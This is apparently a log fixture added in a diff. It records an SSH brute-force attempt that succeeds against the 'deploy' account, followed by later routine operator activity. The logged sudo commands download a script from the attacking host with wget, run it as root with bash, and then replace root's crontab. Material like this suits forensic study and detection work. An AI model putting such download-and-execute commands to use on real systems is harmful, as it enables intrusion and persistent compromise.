@@ -1,0 +1,16 @@
+2026-10-20T02:11:04Z sshd[1822]: Failed password for invalid user admin from 203.0.113.7 port 50212 ssh2
+2026-10-20T02:11:06Z sshd[1822]: Failed password for invalid user admin from 203.0.113.7 port 50214 ssh2
+2026-10-20T02:11:09Z sshd[1823]: Failed password for invalid user test from 203.0.113.7 port 50220 ssh2
+2026-10-20T02:11:12Z sshd[1823]: Failed password for root from 203.0.113.7 port 50224 ssh2
+2026-10-20T02:11:15Z sshd[1824]: Failed password for root from 203.0.113.7 port 50230 ssh2
+2026-10-20T02:11:19Z sshd[1824]: Failed password for deploy from 203.0.113.7 port 50236 ssh2
+2026-10-20T02:11:22Z sshd[1825]: Failed password for deploy from 203.0.113.7 port 50240 ssh2
+2026-10-20T02:11:25Z sshd[1825]: Accepted password for deploy from 203.0.113.7 port 50244 ssh2
+2026-10-20T02:11:26Z sshd[1825]: pam_unix(sshd:session): session opened for user deploy by (uid=0)
+2026-10-20T02:12:40Z sudo: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/wget http://203.0.113.7/x.sh -O /tmp/x.sh
+2026-10-20T02:12:44Z sudo: deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash /tmp/x.sh
+2026-10-20T02:13:02Z crontab[2011]: (root) REPLACE (root)
+2026-10-20T08:58:13Z sshd[2301]: Accepted publickey for operator_b from 10.10.5.21 port 61022 ssh2
+2026-10-20T08:58:13Z sshd[2301]: pam_unix(sshd:session): session opened for user operator_b by (uid=0)
+2026-10-20T09:15:47Z sudo: operator_b : TTY=pts/1 ; PWD=/var/www ; USER=root ; COMMAND=/bin/systemctl restart nginx
+2026-10-20T09:40:02Z sshd[2301]: pam_unix(sshd:session): session closed for user operator_b
